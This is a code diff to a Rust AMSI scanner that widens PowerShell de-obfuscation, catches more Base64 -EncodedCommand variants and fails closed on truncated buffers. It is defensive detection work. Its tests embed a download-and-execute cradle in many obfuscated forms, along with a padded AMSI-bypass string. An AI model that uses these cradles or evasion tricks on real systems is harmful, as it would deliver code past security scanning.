@@ -181,8 +181,10 @@ impl AmsiContentNormaliser {
         }
 
         // Layer 4: Full-budget PowerShell normalisation (honors `max_buffer_kib` up to 4096 KiB
-        // without clipping at `palisade_policy`'s 256 KiB cap).
-        let mut normalised = normalize_ps_within_budget(&char_folded);
+        // without clipping at `palisade_policy`'s 256 KiB cap). Keep the case-preserved
+        // de-obfuscated text so Base64 extraction runs on backtick-stripped + concat-folded input.
+        let deobf = deobfuscate_ps_preserving_case(&char_folded);
+        let mut normalised = collapse_and_lower(&deobf);
 
         // Layer 5: Detect compressed payload wrappers (`GZipStream` / `DeflateStream`).
         if normalised.contains("gzipstream")
@@ -192,11 +194,13 @@ impl AmsiContentNormaliser {
             indicators.insert(EvasionIndicator::CompressedPayload);
         }
 
-        // Layer 6: Iteratively peel nested Base64 payloads (`-enc` / `-encodedcommand` / `frombase64string`).
+        // Layer 6: Iteratively peel nested Base64 payloads (`-enc` / `-encodedcommand` / `frombase64string`)
+        // from the backtick-stripped + concat-folded frontier (preserving Base64 case).
         let mut decoded_stages = Vec::new();
-        let mut frontier = char_folded;
+        let mut frontier = deobf;
         let mut decode_rounds = 0usize;
-        while decode_rounds < MAX_NORMALISATION_DEPTH {
+        let mut decoded_bytes = 0usize;
+        while decode_rounds < MAX_NORMALISATION_DEPTH && decoded_bytes < self.max_bytes {
             let candidates = extract_base64_candidates(&frontier);
             if candidates.is_empty() {
                 break;
@@ -204,6 +208,9 @@ impl AmsiContentNormaliser {
             let mut next_frontier = String::new();
             let mut decoded_any = false;
             for cand in candidates {
+                if decoded_bytes >= self.max_bytes {
+                    break;
+                }
                 if looks_like_gzip_or_zlib_b64(&cand) {
                     indicators.insert(EvasionIndicator::CompressedPayload);
                 }
@@ -212,14 +219,27 @@ impl AmsiContentNormaliser {
                 {
                     decoded_any = true;
                     indicators.insert(EvasionIndicator::Base64EncodedPayload);
-                    let norm_stage = normalize_ps_within_budget(&decoded);
+                    let stage_dashed = normalize_dashes(&decoded);
+                    let stage_de_cmd = strip_cmd_obfuscation(&stage_dashed);
+                    let (stage_char_folded, _) = fold_char_code_sequences(&stage_de_cmd);
+                    let stage_deobf = deobfuscate_ps_preserving_case(&stage_char_folded);
+                    let norm_stage = collapse_and_lower(&stage_deobf);
                     if !norm_stage.is_empty() && !normalised.contains(&norm_stage) {
-                        normalised.push(' ');
-                        normalised.push_str(&norm_stage);
+                        let remaining = self.max_bytes.saturating_sub(decoded_bytes);
+                        let (bounded_stage, _) = truncate_utf8_flag(&norm_stage, remaining);
+                        if !bounded_stage.is_empty() {
+                            decoded_bytes = decoded_bytes.saturating_add(bounded_stage.len());
+                            normalised.push(' ');
+                            normalised.push_str(bounded_stage);
+                        }
                     }
-                    decoded_stages.push(decoded.clone());
-                    next_frontier.push(' ');
-                    next_frontier.push_str(&decoded);
+                    decoded_stages.push(decoded);
+                    if next_frontier.len() < self.max_bytes {
+                        next_frontier.push(' ');
+                        let remaining = self.max_bytes.saturating_sub(next_frontier.len());
+                        let (bounded_next, _) = truncate_utf8_flag(&stage_deobf, remaining);
+                        next_frontier.push_str(bounded_next);
+                    }
                 }
             }
             if !decoded_any {
@@ -338,7 +358,7 @@ impl AmsiRuleEngine {
         }
 
         let norm = self.normaliser.normalise(req.content);
-        let (matched_action, matched_indices) = evaluate_rules_prenormalised(
+        let (mut matched_action, matched_indices) = evaluate_rules_prenormalised(
             req.app_name,
             &norm.normalised_text,
             &norm.normalised_sha256,
@@ -357,6 +377,20 @@ impl AmsiRuleEngine {
             for tag in &rule.mitre_tags {
                 mitre.insert(tag.clone());
             }
+        }
+
+        // Fail closed when content exceeded the scan budget and was truncated:
+        // padding past `max_bytes` cannot hide a payload after the cut.
+        if norm.truncated {
+            matched_rule_ids.push("amsi.buffer_truncated".to_owned());
+            matched_action = match self.mode {
+                ControlLevel::Enforce => Some(ContentRuleAction::Block),
+                ControlLevel::Audit => Some(match matched_action {
+                    Some(ContentRuleAction::Block) => ContentRuleAction::Block,
+                    _ => ContentRuleAction::Audit,
+                }),
+                ControlLevel::Off => matched_action,
+            };
         }
 
         let result = match (self.mode, matched_action) {
@@ -398,7 +432,11 @@ impl AmsiRuleEngine {
             return single;
         };
         let _ = aggregator.record_fragment(req.pid, session_id, req.content);
-        if single.matched_action == Some(ContentRuleAction::Block) {
+        if single.matched_action == Some(ContentRuleAction::Block)
+            || single
+                .evasion_indicators
+                .contains(&EvasionIndicator::BufferTruncated)
+        {
             return single;
         }
         let Some(combined) =
@@ -965,12 +1003,15 @@ impl AmsiTamperProbe {
     }
 }
 
-fn normalize_ps_within_budget(input: &str) -> String {
+fn deobfuscate_ps_preserving_case(input: &str) -> String {
     let de_ticked = strip_ps_backticks(input);
-    let folded = fold_adjacent_string_concat(&de_ticked);
-    let mut out = String::with_capacity(folded.len());
+    fold_adjacent_string_concat(&de_ticked)
+}
+
+fn collapse_and_lower(input: &str) -> String {
+    let mut out = String::with_capacity(input.len());
     let mut prev_ws = true;
-    for ch in folded.chars() {
+    for ch in input.chars() {
         if ch.is_ascii_whitespace() {
             if !prev_ws {
                 out.push(' ');
@@ -991,14 +1032,18 @@ fn strip_ps_backticks(input: &str) -> String {
     let mut out = String::with_capacity(input.len());
     let mut chars = input.chars().peekable();
     let mut in_single = false;
+    let mut in_double = false;
     while let Some(c) = chars.next() {
-        if c == '\'' {
+        if c == '\'' && !in_double {
             in_single = !in_single;
+            out.push(c);
+        } else if c == '"' && !in_single {
+            in_double = !in_double;
             out.push(c);
         } else if c == '`' && !in_single {
             if let Some(&next) = chars.peek() {
                 match next {
-                    'n' | 'r' | 't' | '0' | 'a' | 'b' | 'f' | 'v' => {
+                    'n' | 'r' | 't' | '0' | 'a' | 'b' | 'f' | 'v' if in_double => {
                         out.push(' ');
                         chars.next();
                     }
@@ -1354,50 +1399,86 @@ fn fold_char_code_sequences(input: &str) -> (String, bool) {
     (out, found_any)
 }
 
+/// Maximum Base64 candidates extracted per normalisation round.
+const MAX_BASE64_CANDIDATES: usize = 64;
+/// Maximum `FromBase64String` marker occurrences inspected per round.
+const MAX_BASE64_SCANS: usize = 256;
+
+fn is_encoded_command_flag(flag: &str) -> bool {
+    let Some(name) = flag.strip_prefix(['-', '/']) else {
+        return false;
+    };
+    name == "ec" || (!name.is_empty() && "encodedcommand".starts_with(name))
+}
+
 fn extract_base64_candidates(text: &str) -> Vec<String> {
     let mut out = Vec::new();
     let lower = text.to_ascii_lowercase();
 
-    // 1. FromBase64String('...') / FromBase64String("...")
-    let marker = "frombase64string(";
+    // 1. FromBase64String('...') / FromBase64String ("...") with optional whitespace before `(`.
+    let marker = "frombase64string";
     let mut pos = 0usize;
-    while out.len() < 8 {
+    let mut scanned = 0usize;
+    while out.len() < MAX_BASE64_CANDIDATES && scanned < MAX_BASE64_SCANS {
         let Some(rel) = lower[pos..].find(marker) else {
             break;
         };
-        let start = pos + rel + marker.len();
-        let trimmed = text[start..].trim_start();
-        if let Some(q) = trimmed.chars().next().filter(|c| *c == '\'' || *c == '"') {
-            let inner = &trimmed[1..];
-            if let Some(end) = inner.find(q) {
-                let cand = inner[..end].trim();
-                if cand.len() >= 12 {
-                    out.push(cand.to_owned());
+        scanned += 1;
+        let after_name = pos + rel + marker.len();
+        let rest = &text[after_name..];
+        let trimmed_ws = rest.trim_start();
+        let ws_before_paren = rest.len() - trimmed_ws.len();
+        let mut next_pos = after_name;
+        if let Some(after_paren) = trimmed_ws.strip_prefix('(') {
+            let trimmed_arg = after_paren.trim_start();
+            let ws_after_paren = after_paren.len() - trimmed_arg.len();
+            if let Some(q) = trimmed_arg
+                .chars()
+                .next()
+                .filter(|c| *c == '\'' || *c == '"')
+            {
+                let inner = &trimmed_arg[1..];
+                if let Some(end) = inner.find(q) {
+                    next_pos = after_name + ws_before_paren + 1 + ws_after_paren + 1 + end + 1;
+                    let cand = inner[..end].trim();
+                    if cand.len() >= 4 {
+                        out.push(cand.to_owned());
+                    }
                 }
             }
         }
-        pos = start;
+        pos = next_pos;
     }
 
-    // 2. `-enc` / `-encodedcommand` / `-e` followed by base64 token
+    // 2. All PowerShell `-EncodedCommand` prefixes (`-e`, `-ec`, `-en`, `-enc`, `-encode`,
+    //    `-encoded`, ... and `/` forms), both separated and inline (`-enc:<b64>`, `-enc=<b64>`).
     let tokens: Vec<&str> = text.split_whitespace().collect();
-    for pair in tokens.windows(2) {
-        let flag = normalize_dashes(pair[0]).to_ascii_lowercase();
-        let is_enc_flag = matches!(
-            flag.as_str(),
-            "-e" | "-ec"
-                | "-en"
-                | "-enc"
-                | "-enco"
-                | "-encod"
-                | "-encodedcommand"
-                | "/e"
-                | "/enc"
-                | "/encodedcommand"
-        );
-        if is_enc_flag {
-            let cand = pair[1].trim_matches(['"', '\'']);
-            if cand.len() >= 12 && cand.bytes().all(is_b64_byte) {
+    for (i, tok) in tokens.iter().enumerate() {
+        if out.len() >= MAX_BASE64_CANDIDATES {
+            break;
+        }
+        let dashed = normalize_dashes(tok);
+        if let Some((head, tail)) = dashed.split_once([':', '=']) {
+            let flag = head.to_ascii_lowercase();
+            if is_encoded_command_flag(&flag) {
+                let raw_cand = if tail.is_empty() {
+                    tokens.get(i + 1).copied().unwrap_or("")
+                } else {
+                    tail
+                };
+                let cand = raw_cand.trim_matches(['"', '\'', ';', ')']);
+                if cand.len() >= 8 && cand.bytes().all(is_b64_byte) {
+                    out.push(cand.to_owned());
+                }
+            }
+            continue;
+        }
+        let flag = dashed.to_ascii_lowercase();
+        if is_encoded_command_flag(&flag)
+            && let Some(&next) = tokens.get(i + 1)
+        {
+            let cand = next.trim_matches(['"', '\'', ';', ')']);
+            if cand.len() >= 8 && cand.bytes().all(is_b64_byte) {
                 out.push(cand.to_owned());
             }
         }
@@ -1921,5 +2002,142 @@ mod tests {
         });
         assert_eq!(missed.result, AmsiScanResult::NotDetected);
         assert!(missed.matched_rule_ids.is_empty());
+    }
+
+    #[test]
+    fn oversized_buffer_fails_closed_in_enforce_and_audits_in_audit() {
+        let enforce = AmsiRuleEngine::from_settings(&AmsiSettings {
+            mode: ControlLevel::Enforce,
+            max_buffer_kib: 16,
+            content_rules: vec![ContentRule {
+                id: "custom.allow_prefix".to_owned(),
+                name: "Allow harmless prefix".to_owned(),
+                enabled: true,
+                action: ContentRuleAction::Allow,
+                scope: AmsiAppScope::Any,
+                matcher: ContentRuleMatch::Literal {
+                    needle: "benign-prefix".to_owned(),
+                },
+                mitre_tags: Vec::new(),
+            }],
+            ..Default::default()
+        });
+        let padded = format!(
+            "benign-prefix\n{}\n[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')",
+            " ".repeat(17 * 1024)
+        );
+        let verdict = enforce.scan(&AmsiScanRequest {
+            app_name: "PowerShell",
+            content_name: None,
+            pid: 70,
+            session_id: Some(7),
+            content: &padded,
+        });
+        assert_eq!(verdict.result, AmsiScanResult::Detected);
+        assert_eq!(verdict.matched_action, Some(ContentRuleAction::Block));
+        assert!(
+            verdict
+                .matched_rule_ids
+                .iter()
+                .any(|id| id == "amsi.buffer_truncated")
+        );
+        assert!(
+            verdict
+                .evasion_indicators
+                .contains(&EvasionIndicator::BufferTruncated)
+        );
+
+        let mut agg = AmsiSessionAggregator::default();
+        let sess_verdict = enforce.scan_with_session(
+            &AmsiScanRequest {
+                app_name: "PowerShell",
+                content_name: None,
+                pid: 70,
+                session_id: Some(7),
+                content: &padded,
+            },
+            &mut agg,
+        );
+        assert_eq!(sess_verdict.result, AmsiScanResult::Detected);
+
+        let audit = AmsiRuleEngine::from_settings(&AmsiSettings {
+            mode: ControlLevel::Audit,
+            max_buffer_kib: 16,
+            ..Default::default()
+        });
+        let audit_verdict = audit.scan(&AmsiScanRequest {
+            app_name: "PowerShell",
+            content_name: None,
+            pid: 71,
+            session_id: None,
+            content: &padded,
+        });
+        assert_eq!(audit_verdict.result, AmsiScanResult::NotDetected);
+        assert_eq!(audit_verdict.matched_action, Some(ContentRuleAction::Audit));
+        assert!(
+            audit_verdict
+                .matched_rule_ids
+                .iter()
+                .any(|id| id == "amsi.buffer_truncated")
+        );
+    }
+
+    #[test]
+    fn base64_extraction_handles_backticks_concat_whitespace_colon_and_all_enc_prefixes() {
+        let engine = AmsiRuleEngine::from_settings(&AmsiSettings {
+            mode: ControlLevel::Enforce,
+            ..Default::default()
+        });
+        let payload = "IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1/p')";
+        let b64_u16 = encode_utf16le_b64(payload);
+        let b64_u8 = base64::engine::general_purpose::STANDARD.encode(payload.as_bytes());
+        let split = b64_u8.len() / 2;
+        let (part1, part2) = b64_u8.split_at(split);
+
+        let samples = [
+            // Backtick inside FromBase64String + whitespace before `(` + concatenated Base64 string.
+            format!(
+                "[Text.Encoding]::UTF8.GetString([Convert]::From`Base64String  ( '{part1}' + '{part2}' ))"
+            ),
+            // Backticks in `-enc` flag.
+            format!("powershell -e`nc {b64_u16}"),
+            format!("powershell -en`c {b64_u16}"),
+            // Inline colon & equals syntax (quoted and unquoted).
+            format!("powershell -enc:{b64_u16}"),
+            format!("powershell -enc:'{b64_u16}'"),
+            format!("powershell -encodedcommand:{b64_u16}"),
+            format!("powershell -enc: {b64_u16}"),
+            // All PowerShell `-EncodedCommand` prefixes omitted previously.
+            format!("powershell -encode {b64_u16}"),
+            format!("powershell -encoded {b64_u16}"),
+            format!("powershell -encodedc {b64_u16}"),
+            format!("powershell -encodedco {b64_u16}"),
+            format!("powershell -encodedcom {b64_u16}"),
+            format!("powershell -encodedcomm {b64_u16}"),
+            format!("powershell -encodedcomma {b64_u16}"),
+            format!("powershell -encodedcomman {b64_u16}"),
+            format!("powershell /encode {b64_u16}"),
+            format!("powershell /ec:{b64_u16}"),
+        ];
+
+        for sample in &samples {
+            let v = engine.scan(&AmsiScanRequest {
+                app_name: "PowerShell",
+                content_name: None,
+                pid: 80,
+                session_id: None,
+                content: sample,
+            });
+            assert_eq!(
+                v.result,
+                AmsiScanResult::Detected,
+                "expected base64 payload to be decoded and blocked for: {sample}"
+            );
+            assert!(
+                v.evasion_indicators
+                    .contains(&EvasionIndicator::Base64EncodedPayload),
+                "missing Base64EncodedPayload indicator for: {sample}"
+            );
+        }
     }
 }
